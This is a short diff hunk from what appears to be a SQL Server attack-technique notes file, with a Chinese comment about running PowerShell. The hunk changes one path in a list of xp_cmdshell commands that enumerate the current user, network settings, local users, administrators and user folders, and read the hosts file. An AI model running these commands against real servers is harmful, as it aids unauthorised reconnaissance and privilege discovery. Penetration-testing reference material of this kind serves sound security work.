@@ -230,7 +230,7 @@ EXEC xp_cmdshell 'whoami';
 EXEC xp_cmdshell 'ipconfig /all';
 EXEC xp_cmdshell 'net user';
 EXEC xp_cmdshell 'net localgroup administrators';
-EXEC xp_cmdshell 'dir C:\Users';
+EXEC xp_cmdshell 'dir C:\Users\';
 EXEC xp_cmdshell 'type C:\Windows\System32\drivers\etc\hosts';
 
 -- 执行 PowerShell
